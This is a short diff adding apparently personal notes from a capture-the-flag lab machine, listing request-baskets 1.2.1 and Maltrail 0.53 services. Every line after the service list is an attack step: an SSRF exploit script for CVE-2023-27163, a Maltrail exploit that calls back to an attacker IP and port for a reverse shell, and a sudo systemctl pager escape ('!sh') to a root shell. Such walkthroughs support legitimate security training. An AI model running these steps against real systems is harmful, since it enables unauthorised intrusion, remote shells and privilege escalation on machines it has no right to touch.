@@ -1,0 +1,9 @@
+http://10.10.11.224:55555/
+--> request-baskets v.1.2.1
+port80: Mailtrail v.053
+
+bash ./CVE-2023-27163.sh http://10.10.11.224:55555 http://127.0.0.1:80/login
+python3 mailtrail-exploit.py 10.10.14.161 4554 http://10.10.11.224:55555/zbrzne
+
+puma$ sudo /usr/bin/systemctl status trail.service
+!sh
